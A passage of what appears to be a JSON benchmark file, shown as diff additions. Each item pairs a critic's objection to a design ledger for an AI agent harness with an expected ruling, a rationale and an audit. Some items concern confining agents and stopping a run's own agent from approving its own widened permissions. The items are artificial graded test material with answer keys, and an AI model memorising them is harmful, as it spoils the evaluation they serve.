+   "reason": "The objection attacks a claim the ledger never makes, so FAILS is the right ruling. LANDS and PARTLY aren't defensible: there is no implied rise to remove, and no missing condition to add.\n\n- **The ledger already says the rise is not derived.** The bet's status reads \"Not derived. No premise of this ledger delivers it; no statement is labelled SUPERLINEAR.\"\n- **tm12 says it too:** \"No premise says that M rises with competence; that is the bet, stated with its measurement apart from the statements.\"\n- **df13** allows the SUPERLINEAR label only when a premise delivers the rise, and says none does.\n- **ds13 makes no growth claim.** It is labelled CONSTANT. Calling M \"the principal's judge of whether delegation pays\" points to the M > 1 condition in pm13, not to a trend.\n- **The falsifying case is already planned for.** The bet's falsifier explicitly allows M not rising (\"Then the guarantees are worth a constant factor, and the philosophy says so\").\n- **The repair is redundant.** Its second option, adding a premise and labelling statements SUPERLINEAR, is exactly what df13 already says would be needed.\n\nThe counterexample has an arithmetic error. In the earlier generation, D1 = 2 + 1 + 1 + 1 + 1 = 6, so M = 8/6 ≈ 1.33, not 1.6. M still falls, to about 1.16, so the point survives the error. But a falling M is just what ds13 measures and the bet's falsifier anticipates.\n\nThe objection reads like a real reviewer's: the overclaim worry is plausible, and the careless arithmetic is typical of hand-written objections.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I10d587",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "ds2",
+    "va8"
+   ],
+   "kind": "unsupported-design",
+   "severity": "medium",
+   "objection": "ds2 silently fills every unset spend and time limit from a standing profile or a shipped default and starts the run without asking. That is the wrong default for a system whose whole point is that the principal answers for what a run does. A principal who never chose a budget ends up bound by a vendor's number they may not know exists. The safer design is to hold the first message of a new account until the principal confirms or sets its limits once.",
+   "counterexample": "A new user sends 'refactor the billing module' with no limits set. ds2 fills the shipped default ceiling, and the run spends up to that amount overnight. The user never saw the number before the money was committed. One confirmation prompt at the start would have cost a few seconds and kept the budget truly the principal's.",
+   "repair": "Require an explicit confirmation of limits on the principal channel before the first run of an account, or whenever a limit would come from the shipped default."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference (a different design choice, no error shown)",
+  "rationale": "This is a preference against a chosen value, not an error. va8 is an AXIOM: 'The principal's flow comes first: Eukhe never refuses or holds a principal's message for a missing term and asks nothing before starting.' The objection shows no unbounded exposure. The shipped default has 'no unlimited and no zero value' (df5), ds2 records the source and 'the report's first line names each limit and its source', and 'the account ceiling binds all runs together, so it holds whatever a run's limit came from.' Swapping in a confirmation prompt is a different choice that contradicts an axiom. It does not repair any flaw in the ledger.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection argues against a chosen value, the axiom va8 ('asks nothing before starting'). It does not find a flaw. The ledger already covers the concern: df3 counts terms filled under va8 as the principal's, df5 says the shipped default is never unlimited or zero, and ds2 records each limit's source, names it in the report's first line and caps all runs with the account ceiling. The counterexample's spend is therefore bounded and disclosed. The proposed confirmation step would overturn the axiom rather than sharpen it, so PARTLY is not defensible.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I76cdd3",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm2",
+    "pm8"
+   ],
+   "kind": "invalid-inference",
+   "severity": "high",
+   "objection": "tm2's reservation scheme breaks at a takeover. pm8 says owners crash and are replaced. Once a new owner takes the ledger, it can release the old owner's reservations to stop the run from starving. But an effect the old owner had already launched may still bill. Its reserved worst case then counts twice against the remaining budget, and the reserved total can pass the limit. So the invariant 'the reserved total never exceeds a limit' fails under exactly the failure that pm8 says long runs meet.",
+   "counterexample": "Limit $100. The old owner reserves $40 for a model request, writes its start, launches it, and crashes. The new owner takes over, releases the $40, and reserves $90 for a new batch. The original request then reports $40 of usage, so metered spend reaches $130 against a $100 limit, with no provider overrun involved.",
+   "repair": "Forbid a takeover from releasing any reservation of an effect that may already have launched until its usage report or an authoritative answer arrives."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement (the objection ignores a statement that already handles its case)",
+  "rationale": "tm2 already contains the proposed repair: 'The reservation of a launched effect is released only when its usage report arrives or its target answers authoritatively (va6); a takeover releases only the old owner's reservations with no recorded start, and one held without end is listed in the report.' Step 6 of the derivation covers the scenario directly: 'an effect that has launched may still bill until its usage report or an authoritative answer (va6) settles it, so releasing its reservation earlier would let new reservations exceed the limit; a reservation with no recorded start can launch nothing after the takeover (tm10).' In the counterexample the $40 request has a recorded start, so its reservation is never released.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "I agree: the objection fails, because tm2 already contains the repair it proposes. tm2 says a launched effect's reservation is released only when its usage report or an authoritative answer arrives (va6). It also says a takeover releases only the old owner's reservations that have no recorded start. Step 6 of tm2's derivation walks through this exact case: releasing the reservation of an effect that has launched but not settled would let new reservations exceed the limit, so it is held.\n\nIn the counterexample, the old owner wrote the $40 request's start before launching. tm10 requires that: no launch without an acknowledged start write. So the new owner sees a recorded start and must keep the $40 reserved. Only $60 remains, the $90 batch cannot be reserved, and spend never reaches $130.\n\nThe only reservations a takeover can free are ones with no recorded start. Under tm10 and df6, those can launch nothing after the takeover, because storage refuses a superseded owner's writes. A reservation that never settles is listed in the report.\n\nThe objection misreads the text rather than finding a gap. LANDS would need a real hole and PARTLY a missing condition; neither exists here. It still reads like a genuine reviewer's misreading, since the release rule is packed into one dense clause of tm2.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-I14d6dd",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm7",
+    "df1"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "tm7 says grants 'trace to the principal through the principal channel'. But df1 lets a delegate be software, and df3 lets delegates' approvals count on the principal channel. So a principal can name the run's orchestrator agent as a software delegate for grant decisions. That agent can then approve widened grants for its own children and itself. The trace to the principal becomes a formality, and the claim that grants 'only narrow when passed to a child' rests on an unstated assumption that no delegate belongs to the run.",
+   "counterexample": "A principal configures their orchestrator model, the root agent of the run, as a software delegate allowed to approve network grants up to 50 hosts. The root agent hits a refused send, issues an approval as the delegate for an extra host, and its child gets a grant wider than the root had. Every step was recorded as 'a delegate's decision' on the principal channel.",
+   "repair": "State explicitly that no agent of a run can act as a delegate for that run, and make the core reject approvals from such a source."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "misreading of a definition (the objection treats a defined term in a sense the ledger's definition excludes)",
+  "rationale": "The definition of delegate rules out the counterexample. df1: 'Delegate: a person or software outside the run, never an agent of the run or a program it runs, that the principal names with the kinds of decision it may take and cumulative bounds per run and per account.' df3 adds that the principal channel is a path 'which no agent and no program an agent runs can write' and that 'an agent's message is never one.' A root agent of the run therefore cannot be a delegate by definition, and the 'repair' is already part of the ledger.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The ruling is FAILS: the ledger already states the premise the objection calls unstated. df1 defines a delegate as \"a person or software outside the run, never an agent of the run or a program it runs\". df3 adds that the principal channel is a path \"which no agent and no program an agent runs can write\" and that \"an agent's message is never one\". So the counterexample cannot happen: the root agent cannot be named a delegate, and its approval would not arrive on the principal channel, so it would not count. Both halves of the proposed repair already exist. The ban is in df1, and the rejection follows from df3's authenticated channel, which the trusted base lists (df6). Grants passed to children are also bounded by va2, the subset rule in tm11 and the delegate's recorded bounds. The residual case is the same model running outside the run as a delegate. That is a principal's choice within recorded bounds, and its decisions are recorded as a delegate's, so it is not the flaw claimed. PARTLY does not hold up, because no condition or sharper term is missing. LANDS does not either, because nothing is false or contradictory. The objection still reads like a genuine reviewer's: it is coherent, and missing a clause in a long definition is a realistic mistake.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-If0ff49",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "df8"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "df8's label rule cannot produce 'verified'. The cascade reads: failed if any check is refuted; else unverified if there is none or any is undecided; else 'checks passed' with each qualifier that applies; else verified. After the first two branches, every remaining case satisfies the 'checks passed' branch, which has no condition except that the earlier branches did not fire. So the final 'else verified' can never be reached. The ledger's top label is therefore empty, and tm3 ('verified confirms the principal's checks only') and ds4 (which states what 'verified' confirms) make claims about a label the harness can never issue.",
+   "counterexample": "Take a run where every check is confirmed, confinement is in force, no reviewer model flags the process, and no software delegate amended the checks. Read literally, 'checks passed with each qualifier that applies' fires with an empty list of qualifiers, and the run is labelled 'checks passed', not 'verified'. Every other run gets either a lower label or 'checks passed', so none is ever 'verified'.",
+   "repair": "Delete 'verified' from the ledger, or rewrite df8 so the label is a single grade with no qualifier tier."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "ambiguous-term / overclaimed contradiction",
+  "rationale": "What is real: the clause \"else 'checks passed' with each qualifier that applies; else verified\" has two defensible readings. On the literal reading, the 'checks passed' branch fires even with zero qualifiers, which leaves 'verified' unreachable. On the intended reading, it fires only when at least one qualifier applies. The text does not say 'if any qualifier applies', so a reviewer is right to flag the wording. What is overstated: the obvious and defensible reading (qualifiers present → 'checks passed'; none → verified) makes the rule consistent. tm3 and ds4 are not vacuous, and deleting the label is the wrong fix. The minimal repair is to write \"else, if any qualifier applies, 'checks passed' with each that applies; else verified\". Since this is an ambiguity, not a contradiction, the objection is PARTLY, not LANDS.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "The wording problem is real. df8 says \"else 'checks passed' with each qualifier that applies; else verified\" and never says the 'checks passed' branch needs at least one qualifier. Read literally, that branch also fires with an empty list of qualifiers, so 'verified' can never be reached. But the closing \"else verified\" only makes sense if 'checks passed' requires a qualifier, so the intended rule is easy to recover: confirmed checks plus a qualifier give 'checks passed', confirmed checks with no qualifier give 'verified'. On that reading nothing contradicts anything, and tm3 and ds4 talk about a label the harness can actually issue. The objection's core claims (that this is a contradiction, that the top label is empty, that 'verified' should be deleted) are overstated, and the proposed fix goes too far. The statement survives with sharper wording, for example \"else, if any qualifier applies, 'checks passed' with each that applies; else verified\". That is the PARTLY case. LANDS would require the statement to fail as intended, and FAILS would ignore a real ambiguity in a ledger that has to be unambiguous.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B513ff5",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "pm9"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "high",
+   "objection": "pm9 makes two empirical claims: that resources are shared among runs and agents, and that demand for them rises with competence. Its only falsifier is 'Contention for provider quotas disappears for multi-agent work by 2029.' That tests neither claim. Demand could stay flat or fall with competence while some quota contention remains, and the falsifier would never fire. Shared money, machines and stores are not tested at all. The LINEAR label rests on the rising-demand clause, so pm9 is an unfalsifiable premise holding up tm2, tm4, tm5 and pm12. It should be demoted to an axiom or removed.",
+   "counterexample": "From 2026 to 2028, more capable models finish the same work with fewer, larger requests, so per-account demand on provider rate limits falls. Some quota contention still occurs in multi-agent runs. pm9's 'demand rises' is false, yet its falsifier is not met and the premise stands.",
+   "repair": "Reclassify pm9 as an AXIOM, or remove it and re-derive the dependents without it."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "falsifier coverage",
+  "rationale": "What is real: pm9's text claims 'demand for them rises with competence' and lists money, rate limits, quota, machines, stores and models. Its falsifier ('Contention for provider quotas disappears for multi-agent work by 2029') tests only whether quota contention persists. It does not test rising demand or the non-quota resources, so the trend clause behind the LINEAR label has no falsifier. What is overstated: the premise is not unfalsifiable as a whole. Its core claim, that resources are shared and contended, has a falsifier. The dependents mostly need only that sharing (tm2 step 3: 'Runs share money and quotas (pm9), so limits exist above runs too'; tm4 and tm5 likewise), and that survives even if demand is flat. The right repair is to add a falsifier for the demand trend, or narrow the claim, not to demote or delete the premise. So PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY. pm9 claims two things. First, resources are shared: money, rate limits, quotas, machines, stores and models. Second, demand for them rises with competence. Its only falsifier is that quota contention for multi-agent work disappears by 2029. That falsifier says nothing about the demand trend and nothing about the shared resources other than quotas. The LINEAR label's argument (\"Demand grows with what agents can do\") rests on the trend clause, and nothing could ever refute that clause. So that part of the objection is real.\n\nBut pm9 is not unfalsifiable as a whole. The sharing and contention claim can be tested. The dependents mostly cite only sharing:\n- tm2 step 3: \"Runs share money and quotas\"\n- tm4 step 5: runs share stores and models\n- tm5: reservations other runs need\n- ds7\n\npm12 cites \"contention per use of shared resources\", which needs contention to persist, not demand to rise. Demoting pm9 to an AXIOM would be wrong because it is an empirical claim. Removing it would break several derivations for no reason. The right fix is to add a falsifier for the demand trend, for example flat or falling demand per account at fixed prices over 2026-2028, and to cover the non-quota resources, or else to narrow the claim. That is a PARTLY repair. LANDS would overstate the defect, and FAILS would ignore a falsifier that really doesn't test the trend clause.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Bef4079",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm11"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
+   "objection": "tm11 says that once an agent has read data marked L, 'every effect it causes ... carries at least L'. Marks never go down, with no exception. Yet ds9 counts 'release demands per run', and va7 says the principal bounds where data goes, which implies the principal can authorise data to go somewhere. Under tm11, no principal decision can ever release data: an agent that read one secret file can never emit anything but secret effects, even when the principal explicitly approves publishing a sanitised summary. tm11 contradicts the release mechanism of ds9 and makes the principal's own authority over data flow (va2, va7) unusable.",
+   "counterexample": "An agent reads a private dataset and computes an aggregate statistic. The principal, on the principal channel, approves publishing the aggregate. Under tm11 the publishing effect still carries 'private', so it can go only to destinations granted for 'private', never to a public endpoint. That defeats the principal's decision, which va2 says is the principal's alone.",
+   "repair": "Drop mark propagation from tm11 and leave data flow to ds9's grants."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "unstated scope / overclaimed contradiction",
+  "rationale": "What is real: tm11's text 'once an agent has read data marked L, every effect it causes ... carries at least L' states monotonic carrying with no principal-authorised exception. ds9 mentions 'release demands per run are counted', but 'release' is defined nowhere, and the ledger never says whether a release lowers a mark or grants a destination for it. That scope is left open. What is overstated: there is no contradiction. ds9 lets marked data leave 'only through a destination granted for that mark', so an effect can keep mark L and still leave through a destination the principal granted for L. That is consistent with tm11 and with va7, and the principal's authority is exercised through grants, not by lowering marks. Removing mark propagation would gut va7. The fix is to state whether a principal-channel release may lower a mark, and to define release. So PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": false,
+   "correct_ruling": "FAILS",
+   "reason": "I'd rule FAILS, not PARTLY. The objection targets tm11, and tm11 holds up as written.\n\n1. **The contradiction is already answered by ds9.** Marked data \"leaves only through a destination granted for that mark.\" A principal who wants to publish the aggregate can grant the public endpoint for \"private\" on the principal channel. Grants are per target and per time (df5), and an approval binds to the one effect it names (ds7). So the publishing effect can keep its \"private\" mark and still go to the public endpoint. The counterexample's \"never to a public endpoint\" is simply false.\n\n2. **The principal's authority is not unusable.** It is exercised through grants (va2, va7, tm7), not by lowering marks. The proposed repair, dropping mark propagation, would gut va7.\n\n3. **The ambiguity the rationale finds is not in tm11.** The rationale's surviving point, that \"release\" is undefined, concerns the wording of ds9. Saying whether a release lowers a mark adds no condition, sharper term or missing premise to tm11, so it can't support PARTLY on tm11. At most it is a separate note about ds9.\n\n4. **The rationale undercuts itself.** It concedes there is no contradiction and that the repair is wrong. That leaves nothing that lands against tm11, so the careful ruling is FAILS.",
+   "looks_real": true
+  },
+  "kept": false,
+  "sid": "S9-B1d2c51",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "pm11"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "pm11 says escapes from listed confinement and isolation mechanisms 'are patched within 90 days of disclosure'. As a universal claim it is already false: kernel and container-runtime escape classes have stayed unfixed in deployed versions well beyond 90 days. Because ds10 depends on pm11, and confinement in force (df9) is what licenses tm1(b)'s guarantees for programs, a false pm11 makes every confinement-based guarantee and the absence of the 'unconfined' qualifier unsound. pm11 must be dropped, and the ledger must concede that no guarantee about program behaviour holds.",
+   "counterexample": "A listed mechanism, pinned at version v on the release's list, has an escape disclosed. The upstream project ships a fix in 30 days, but in version v+1. Installations on v stay exploitable for a year. Read as 'deployed in the listed version', pm11 is false. Read as 'a fix exists upstream', it holds, yet the run is still exposed.",
+   "repair": "Delete pm11 and remove confinement from tm1(b), so that no guarantee ever depends on confinement."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "ambiguous-term / overclaimed consequence",
+  "rationale": "What is real: 'patched' in pm11 has two defensible readings. One is that a fix is published upstream. The other is that the mechanism and version on the release's list (df9: 'a confinement mechanism and version on the release's list') is fixed or replaced in deployments. The falsifier ('stays unpatched in a listed mechanism') does not settle which. The two can diverge, and only the second bears on the run. What is overstated: pm11 does not carry the soundness of confinement claims. df9 defines confinement in force as running 'under a listed mechanism with no known escape as of the report's date', so an unpatched known escape means confinement is not in force and the label carries 'unconfined' (ds10). Reports stay honest even if pm11 is false; only how often confinement is in force changes. Deleting pm11 or tm1(b)'s confinement clause is unwarranted. The fix is to state that 'patched' means fixed or delisted in the listed version. So PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I checked the ruling against the ledger, and PARTLY is right.\n\n**What is real.** \"Patched\" in pm11 can be read two ways:\n- a fix is published upstream; or\n- the listed mechanism and version (df9 lists both) is fixed or removed from the list.\n\npm11's falsifier (\"stays unpatched in a listed mechanism\") does not settle which reading is meant. The counterexample shows the two can come apart: a fix ships upstream in v+1 while v stays exploitable for a year. Only the second reading bears on whether a run is exposed.\n\n**What is overstated.** pm11 does not carry the soundness of the confinement claims. df9 says confinement is in force only if every program ran under a listed mechanism \"with no known escape as of the report's date.\" So an escape that is disclosed but unpatched means confinement is not in force. Under ds10 the label then carries 'unconfined', and tm1(b) and tm7 already say that guarantees about program behaviour hold only while confinement is in force. Reports stay honest even if pm11 is false. Its falsity would only lower how often confinement is in force, which is why ds10 cites pm11 and why pm11 is labelled CONSTANT.\n\n**Why not LANDS or FAILS.** The objection's demands are to delete pm11 and to give up every guarantee about program behaviour. Neither follows. LANDS would also need pm11 to be false or unsupported in a way that rewording cannot fix. But on the reading \"fixed in, or removed from, the listed version\", whether pm11 holds is largely up to Eukhe's own release list, so it can hold. FAILS is ruled out because the ambiguity is genuine and pm11 needs a sharper term.\n\n**Does it look real?** Yes. A real reviewer could raise this, though the counterexample sets out both readings rather neatly.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B43ea47",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "va6"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "va6 treats key deduplication as making a second launch harmless for good. Real targets keep idempotency keys only for a retention window, often 24 hours or a few days. Once the window has passed, a relaunch with the same key is a fresh launch. Whether a relaunch is safe then depends on elapsed time, which is exactly what va6 says never makes a relaunch safe. So the rule contradicts itself and in practice allows duplicate payments after long parks or takeovers.",
+   "counterexample": "A payment API's declared contract says 'deduplicates by Idempotency-Key'. The key expires after 24 hours. A run is parked for 30 hours after a crash, then relaunches the payment under va6's key clause. The provider charges a second time.",
+   "repair": "Make the key clause conditional: 'it deduplicates by a key, and the relaunch falls within the deduplication window its contract declares, measured by the harness clock with its stated error'. Treat a relaunch outside the window like an undeclared one."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "hidden-premise / unstated condition",
+  "rationale": "Real: the parenthetical '(it deduplicates by a key)' reads as if any key deduplication is enough. va6 never says that deduplication is often bounded in time, so a reader can license a relaunch after the window has closed. Overstated: va6 is not self-contradictory, and the rule as written does not allow the duplicate. The governing condition is 'the target's declared contract makes a second launch harmless'. A contract that declares a 24-hour window does not make a launch at 30 hours harmless, so the main clause already excludes the counterexample. 'Elapsed time alone never makes a relaunch safe' forbids treating time as proof that the first launch failed. It does not forbid time limiting a declared guarantee. Since the window condition is implicit but the rule's text excludes the harm, the right ruling is PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY. va6 does not contradict itself. Its governing condition is that the target's declared contract makes a second launch harmless. A key kept for only 24 hours does not make a launch at 30 hours harmless, so the main clause already excludes the counterexample. 'Elapsed time alone never makes a relaunch safe' forbids treating time as proof that the first launch failed. It does not forbid time from limiting a declared guarantee. There is a second point against the counterexample: the contract declares 'deduplicates by Idempotency-Key' and says nothing of the expiry. That is a flawed tool contract, and tools' declared contracts are in the trusted base (df6), so the harm traces to the trusted base, not to va6. The objection still has a real point. The parenthetical '(it deduplicates by a key)' reads like a definition of 'harmless', so a reader could approve any keyed relaunch. Stating that deduplication must cover the relaunch, for example through a declared retention window, is the sharper term PARTLY calls for. FAILS is arguable but weaker, because the parenthetical's ambiguity is real. LANDS is not defensible: va6 is not self-contradictory and, read as written, does not allow the duplicate payment. One caution on the proposed repair: a window measured by the clock brings in the clock, while tm10 says its argument uses no clock. The clock is in the trusted base, so this can be handled, but the dependency should be stated if the repair is adopted.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B565b5f",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm8"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "tm8 says an effect is undoable whenever it falls 'inside a snapshot'. Many files in a scope are watched by things outside the harness: sync clients, CI hooks, editors, backup agents. A file write inside the snapshotted scope can therefore spread to the outside world before any restore. Restoring the snapshot puts back the bytes but does not undo the spread. So tm8 wrongly classes such writes as reversible and lets them skip the irreversible allowance.",
+   "counterexample": "The contract's scope is a folder that a cloud-sync client mirrors to colleagues. An agent writes a file there containing secret data. The snapshot restore later removes it locally, but the copy has already synced to other people's machines.",
+   "repair": "Add a condition: 'inside a snapshot whose scope the harness declares unobserved by any process outside the run, or else the write counts as a send to each declared observer'. Have ds8 classify scope writes by that declaration."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "scope left open",
+  "rationale": "Real: tm8 and df12 assume the snapshotted scope is read by nothing outside the harness, and neither states it. 'Inside a snapshot' leaves open whether outside observers of the scope count. The sync case shows a consequence that no restore undoes, which df12 defines as irreversible. Overstated: tm8 is not false as a whole. The write itself, the core-decided effect, is undone by the restore. tm1(a) and (b) already confine guarantees to the core's decisions and to consequences bounded under confinement, and a third-party sync process acting on the scope is a consequence outside the core's decisions. The objection also skips va7, which tm8 cites, and the mark rules of ds9 and tm11, which cover where marked data may flow. The hidden assumption about observers is genuine, but tm8 is not false, so the right ruling is PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I agree with PARTLY, but for reasons other than the rationale's. tm8 says effects are undoable \"only\" inside a snapshot, which is a necessary condition. Its next clause, though, makes anything outside a snapshot irreversible by default, so in practice it treats writes inside a snapshot as reversible: they skip the allowance. df12 calls an effect irreversible if it \"may have a consequence no later effect can undo\". A synced copy on colleagues' machines is exactly that kind of consequence, so for a scope that something outside the run watches, tm8's sorting contradicts df12. tm8 also never says that nothing outside the harness reads the scope, and neither does df12's snapshot definition. The fix is to add that condition, which makes this PARTLY rather than a refutation of the whole rule: for a scope nobody outside the run reads, the rule is still right. LANDS is arguable but weaker, since the statement holds once the condition is stated. Two of the rationale's points are weak. \"The write itself is undone\" misreads df12, which is about consequences, not the write. And va7, ds9 and tm11 do not cover a third-party sync process: what it copies is not an effect the core decides, so marks never apply to it. The tm1(a)/(b) point holds only in part. The leak is outside the core's decisions, but sorting effects into reversible and irreversible is itself a core decision, so tm1 does not excuse the gap.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-B4ce8bb",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "pm3"
+   ],
+   "kind": "equivocation",
+   "severity": "medium",
+   "objection": "pm3 moves between two denominators. It first says 'among runs ... at least 0.1 % pass it by gaming', which is a rate per run. It then says 'the rate per check does not fall', which is a rate per check or per judging. As competence rises, runs carry more checks and more judgings. So a per-run rate can stay flat while the per-check rate falls, or the reverse. The premise asserts both and pins down neither, so it can never be falsified: any audit result can be read against whichever denominator survives.",
+   "counterexample": "Generation A runs have 2 checks each; generation B runs have 10. The per-run gaming rate holds at 0.2 %, while the per-check rate falls from 0.1 % to 0.02 %. One reading confirms pm3 and the other falsifies it.",
+   "repair": "Fix one unit, for example 'per check judged in a run that optimises toward it', and state the floor and the trend in that unit. Have tm12 convert it to S_G per accepted contract explicitly."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "term with two defensible readings",
+  "rationale": "Real: 'among runs ... at least 0.1 %' and 'the rate per check' are different denominators, and the statement never says how they relate. A judge could honestly read the floor as per run and the trend as per check. Overstated: pm3 is not unfalsifiable. Its falsifier names a concrete procedure, 12 months of recall-corrected blind audits with seeded and adaptive red-team gaming, and concrete outcomes: a rate under 0.1 %, or a fall per generation 2026-2028. Either reading gives a testable claim. Each condition is checkable, and the falsifier is stated in terms of 'the rate', most naturally the per-check one. Only the unit is ambiguous, so the right ruling is PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": false,
+   "correct_ruling": "FAILS",
+   "reason": "pm3 does not actually switch denominators. Its population is 'runs in which agents optimise toward a check', and 'pass it' refers back to that same check. So the floor already counts run-check pairs: of the runs optimising toward a given check, the share that pass that check by gaming. 'The rate per check does not fall' then reads most naturally as 'for each check, that same rate does not fall'. Both halves use one unit.\n\nThe counterexample needs a per-run rate defined as 'any check gamed in the run', which the text never states. With 2 checks per run versus 10, the per-pair rate is what pm3 constrains, and the counterexample's 0.02 % per check would falsify it under the only reading the grammar supports. The falsifier ('the rate', audited by seeded and red-team gaming) uses that unit too, so the unfalsifiability charge fails, as the rationale itself concedes.\n\nThe rationale says a judge 'could honestly read the floor as per run'. That rests on ignoring 'it'. At most this is a wording improvement, for example spelling out 'per run and check'. The proposed conversion to S_G per accepted contract belongs to tm12 and pm12, not to pm3. So FAILS is at least defensible, and PARTLY is not the only ruling a sceptical judge could give.",
+   "looks_real": true
+  },
+  "kept": false,
+  "sid": "S9-Bc74b62",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "pm8"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "medium",
+   "objection": "pm8 claims that a run lasting hours or days meets crashes, restarts, pauses or provider failures. Its falsifier triggers only if the measured failure rate per process-hour is exactly zero. Any nonzero rate, however small, leaves the premise standing. That holds even at one failure per 10,000 process-hours, where typical 8-hour runs almost never meet a failure. In practice the falsifier can never fire, so pm8 is unfalsifiable and cannot support the at-most-once and liveness machinery of tm10 and tm5.",
+   "counterexample": "Production measures 1 failure per 50,000 process-hours, so about 0.02 % of 10-hour runs ever meet one. 'A run lasting hours or days meets such failures' is false for nearly every run. Yet the zero-rate falsifier is not triggered.",
+   "repair": "Either weaken the claim to 'may meet' and keep the zero-rate falsifier, or keep 'meets' and set the falsifier at a threshold. For example: 'the share of runs longer than 8 hours that meet at least one such failure is below 1 %'."
+  },
+  "expected": "PARTLY",
+  "acceptable": [
+   "PARTLY"
+  ],
+  "category": "falsifier mismatched to claim strength",
+  "rationale": "Real: 'a run lasting hours or days meets such failures' can be read as 'typically meets', and the zero-rate falsifier is far weaker than that reading. The falsifier and the claim are mismatched in strength. Overstated: pm8 is not unfalsifiable. It has a second falsifier with real bite, 'process-hours per accepted contract fall, 2026-2028'. The zero-rate falsifier also matches the reading that tm10 actually relies on: tm10's guarantee is 'whatever the timing of crashes, pauses and takeovers' and needs only that failures can occur, not that they are frequent. The rate's size matters through S_G in tm12, which is measured, not taken from pm8. Since the weak-falsifier issue is real but the premise is neither empty nor load-bearing in the way claimed, the right ruling is PARTLY.",
+  "class": "BORDERLINE",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "PARTLY",
+   "reason": "I checked pm8, its falsifiers, and the statements that use it (tm10, tm5, tm2 step 6, pm12). The objection has a real point. \"A run lasting hours or days meets such failures\" reads as \"typically meets\", but the first falsifier fires only at a measured rate of exactly zero, which is far weaker than that reading. So the wording is ambiguous, and the premise survives only with a sharper term, such as \"may meet\" or \"meets them at a nonzero rate per process-hour\".\n\nThe objection overstates its case in three ways:\n1. pm8 as a whole can be falsified. The second falsifier, \"process-hours per accepted contract fall, 2026-2028\", has real bite. It tests the second clause, not the \"meets\" clause, but that second clause is what pm12 and the scaling labels depend on.\n2. tm10 and tm5 need only that failures can happen. tm10 holds \"whatever the timing of crashes, pauses and takeovers\" and \"uses no clock\". A rare-failure world does not weaken their support, so the claim that pm8 \"cannot support\" them is wrong.\n3. How often failures happen matters only through S_G in tm12, and that is measured (ds13), not taken from pm8.\n\nSo LANDS goes too far, because the premise is neither empty nor load-bearing in the way claimed. FAILS ignores the real mismatch between the claim's strength and the falsifier. PARTLY, with the wording sharpened, is the ruling to give.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S9-Bac27cd",
+  "version": 9
+ },
+ {
+  "objection": {
+   "ids": [
+    "tm6"
+   ],
+   "kind": "contradiction",
+   "severity": "high",
